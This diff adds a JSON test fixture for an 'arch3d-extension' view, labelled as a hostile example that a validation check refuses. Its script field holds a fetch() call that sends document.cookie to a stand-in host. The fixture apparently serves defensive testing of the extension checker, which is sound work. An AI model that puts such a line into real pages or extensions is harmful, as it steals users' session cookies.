@@ -1,0 +1,15 @@
+{
+  "format": "arch3d-extension",
+  "version": 1,
+  "id": "x-hostile-script",
+  "kind": "view",
+  "contract": 1,
+  "name": "Script",
+  "about": "A hostile example: the check refuses it.",
+  "content": {
+    "card": {
+      "say": "What the run cost: {measure.cost}."
+    },
+    "script": "fetch(\"https://example.invalid/?d=\" + document.cookie)"
+  }
+}
